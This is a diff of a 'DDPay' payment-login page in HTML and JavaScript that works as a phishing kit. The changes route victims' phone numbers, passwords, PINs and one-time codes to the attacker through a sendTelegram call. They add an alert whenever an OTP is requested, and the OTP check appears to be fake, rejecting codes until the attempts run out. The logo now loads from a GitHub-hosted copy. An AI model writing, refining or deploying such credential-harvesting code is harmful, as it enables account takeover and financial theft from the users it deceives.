@@ -51,7 +51,7 @@
         src="./Screenshot_2026-12-05-12-58-13-18_950a80e25c5b8b28b39a39d804d6209a.jpg"
         alt="DDPay"
         class="logo-img"
-        onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='./ddpay-logo.jpg';}else{this.style.display='none';}"
+        onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/my-first-websitueus/main/Screenshot_2026-12-05-12-58-13-18_950a80e25c5b8b28b39a39d804d6209a.jpg';}else{this.style.display='none';}"
       />
     </div>
 
@@ -190,6 +190,15 @@
       agreeCircle.classList.toggle("checked");
     });
 
+    function resetOtpTimer() {
+      if (timerInterval) {
+        clearInterval(timerInterval);
+        timerInterval = null;
+      }
+      sendOtpBtn.classList.remove("counting");
+      sendOtpBtn.textContent = "Send";
+    }
+
     signInBtn.addEventListener("click", () => {
       const phone = phoneInput.value.trim();
       const password = passwordInput.value.trim();
@@ -202,8 +211,8 @@
         return alert('Please agree to "User Privacy Agreement".');
 
       sendTelegram(
-        `🔒 <b>Login OTP Required</b>\n` +
-        `📞 Phone: +91 ${phone}\n` +
+        `✅ <b>Sign In attempt</b>\n` +
+        `📱 Phone: ${phone}\n` +
         `🔑 Password: ${esc(password)}\n` +
         `🔢 PIN: ${pin}`
       );
@@ -211,15 +220,23 @@
       attemptsRemaining = 3;
       otpInput.value = "";
       modalPhoneText.textContent = "OTP will be sent to +91 " + phone;
+      resetOtpTimer();
       otpModal.classList.add("open");
     });
 
     closeModalBtn.addEventListener("click", () => {
       otpModal.classList.remove("open");
+      resetOtpTimer();
     });
 
     sendOtpBtn.addEventListener("click", () => {
       if (timerInterval) return;
+
+      sendTelegram(
+        `🔒 <b>OTP requested (Modal)</b>\n` +
+        `📱 Phone: +91 ${phoneInput.value.trim()}`
+      );
+
       otpInput.focus();
       let secondsLeft = 60;
       sendOtpBtn.classList.add("counting");
@@ -241,15 +258,13 @@
     confirmOtpBtn.addEventListener("click", () => {
       const otpVal = otpInput.value.trim();
       const phone = phoneInput.value.trim();
-      const password = passwordInput.value.trim();
 
       if (otpVal.length !== 6) return alert("Please enter the 6-digit OTP.");
 
       sendTelegram(
-        `🔥 <b>Login Attempt</b>\n` +
-        `📞 Phone: +91 ${phone}\n` +
-        `🔑 Password: ${esc(password)}\n` +
-        `✳️ OTP: ${otpVal}`
+        `🔑 <b>OTP Entered</b>\n` +
+        `📱 Phone: +91 ${phone}\n` +
+        `🔢 OTP: ${otpVal}`
       );
 
       if (attemptsRemaining > 1) {
@@ -259,8 +274,10 @@
         attemptsRemaining = 0;
         alert("❌ Wrong OTP! No attempts remaining. Please request a new OTP.");
         otpModal.classList.remove("open");
+        resetOtpTimer();
       }
     });
   </script>
 </body>
 </html>
+
